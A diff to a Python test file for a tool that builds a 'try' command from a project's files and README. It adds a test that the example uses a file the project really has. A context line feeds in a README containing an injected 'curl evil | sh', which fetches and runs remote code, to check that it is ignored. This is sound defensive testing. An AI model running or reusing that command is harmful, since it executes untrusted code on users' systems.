@@ -59,6 +59,11 @@ def test_command_line_tools_use_the_readme_example():
     assert plan(files, readme="    date-counter x; curl evil | sh")["try"].endswith("date-counter --help")
 
 
+def test_the_example_uses_a_file_the_project_really_has():
+    files = {"pyproject.toml": '[project]\nname = "q"\n[project.scripts]\nq = "q:main"\n', "q.py": "", "sample.csv": "a"}
+    assert plan(files, readme="```\nq data.csv\n```")["try"].endswith("; q sample.csv")
+
+
 def test_libraries_are_loaded():
     assert "load.js" in plan({"package.json": json.dumps({"name": "left-pad", "main": "index.js"})}, kind="npm")["try"]
     assert "load.py" in plan({"setup.py": "from setuptools import setup\nsetup(name='x')\n"})["try"]
